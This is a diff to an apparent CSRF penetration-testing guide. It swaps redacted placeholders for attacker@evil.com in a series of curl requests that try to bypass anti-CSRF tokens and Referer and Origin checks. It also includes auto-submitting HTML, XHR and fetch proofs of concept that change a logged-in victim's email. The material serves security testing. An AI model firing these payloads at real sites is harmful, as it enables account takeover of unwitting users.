@@ -48,7 +48,7 @@ Host: target.example.com
 Cookie: session=abc123def456
 Content-Type: application/x-www-form-urlencoded
 
-email=<EMAIL-REDACTED>
+email=newemail@example.com
 
 # Check for anti-CSRF protections:
 # - CSRF tokens in form fields or headers
@@ -70,35 +70,35 @@ curl -s -b "session=abc123" \
 # Test 1: Remove the CSRF token entirely
 curl -s -X POST \
   -b "session=abc123" \
-  -d "email=<EMAIL-REDACTED>" \
+  -d "email=test@evil.com" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 
 # Test 2: Send empty CSRF token
 curl -s -X POST \
   -b "session=abc123" \
-  -d "email=<EMAIL-REDACTED>&csrf_token=" \
+  -d "email=test@evil.com&csrf_token=" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 
 # Test 3: Use a random/invalid CSRF token
 curl -s -X POST \
   -b "session=abc123" \
-  -d "email=<EMAIL-REDACTED>&csrf_token=AAAAAAAAAA" \
+  -d "email=test@evil.com&csrf_token=AAAAAAAAAA" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 
 # Test 4: Reuse an expired/old CSRF token
 curl -s -X POST \
   -b "session=abc123" \
-  -d "email=<EMAIL-REDACTED>&csrf_token=previously_captured_token" \
+  -d "email=test@evil.com&csrf_token=previously_captured_token" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 
 # Test 5: Use User B's CSRF token with User A's session
 curl -s -X POST \
   -b "session=user_a_session" \
-  -d "email=<EMAIL-REDACTED>&csrf_token=user_b_csrf_token" \
+  -d "email=test@evil.com&csrf_token=user_b_csrf_token" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 ```
@@ -121,7 +121,7 @@ curl -s -I "https://target.example.com/login" | grep -i "set-cookie"
 curl -s -X POST \
   -b "session=abc123" \
   -H "Referer: " \
-  -d "email=<EMAIL-REDACTED>&csrf_token=valid_token" \
+  -d "email=test@evil.com&csrf_token=valid_token" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 
@@ -129,7 +129,7 @@ curl -s -X POST \
 curl -s -X POST \
   -b "session=abc123" \
   -H "Referer: https://evil.example.com/attack" \
-  -d "email=<EMAIL-REDACTED>&csrf_token=valid_token" \
+  -d "email=test@evil.com&csrf_token=valid_token" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 
@@ -137,7 +137,7 @@ curl -s -X POST \
 curl -s -X POST \
   -b "session=abc123" \
   -H "Origin: https://evil.example.com" \
-  -d "email=<EMAIL-REDACTED>" \
+  -d "email=test@evil.com" \
   "https://target.example.com/api/account/change-email" \
   -w "%{http_code}"
 ```
@@ -162,7 +162,7 @@ Use Burp's built-in CSRF PoC generator for rapid testing.
     <h1>Loading...</h1>
     <form action="https://target.example.com/api/account/change-email"
           method="POST" id="csrf-form">
-      <input type="hidden" name="email" value="<EMAIL-REDACTED>" />
+      <input type="hidden" name="email" value="attacker@evil.com" />
     </form>
     <script>
       document.getElementById('csrf-form').submit();
@@ -184,7 +184,7 @@ For JSON APIs and other non-standard content types, use advanced techniques.
           enctype="text/plain"
           id="csrf-form">
       <input type="hidden"
-             name='{"email":"<EMAIL-REDACTED>","ignore":"'
+             name='{"email":"attacker@evil.com","ignore":"'
              value='"}' />
     </form>
     <script>
@@ -199,7 +199,7 @@ var xhr = new XMLHttpRequest();
 xhr.open("POST", "https://target.example.com/api/account/change-email", true);
 xhr.setRequestHeader("Content-Type", "application/json");
 xhr.withCredentials = true;
-xhr.send(JSON.stringify({"email": "<EMAIL-REDACTED>"}));
+xhr.send(JSON.stringify({"email": "attacker@evil.com"}));
 </script>
 
 <!-- CSRF via fetch API -->
@@ -208,7 +208,7 @@ fetch("https://target.example.com/api/account/change-email", {
   method: "POST",
   credentials: "include",
   headers: {"Content-Type": "application/x-www-form-urlencoded"},
-  body: "email=<EMAIL-REDACTED>"
+  body: "email=attacker@evil.com"
 });
 </script>
 
@@ -316,7 +316,7 @@ A settings page changes state via GET request (`/settings?disable_2fa=true`). Si
 1. Authenticate as victim at https://target.example.com
 2. Host the following HTML on an attacker-controlled server
 3. Trick victim into visiting the attacker page while authenticated
-4. The victim's email is changed to <EMAIL-REDACTED> without consent
+4. The victim's email is changed to attacker@evil.com without consent
 
 ### Anti-CSRF Defenses Tested
 | Defense | Present | Enforced |
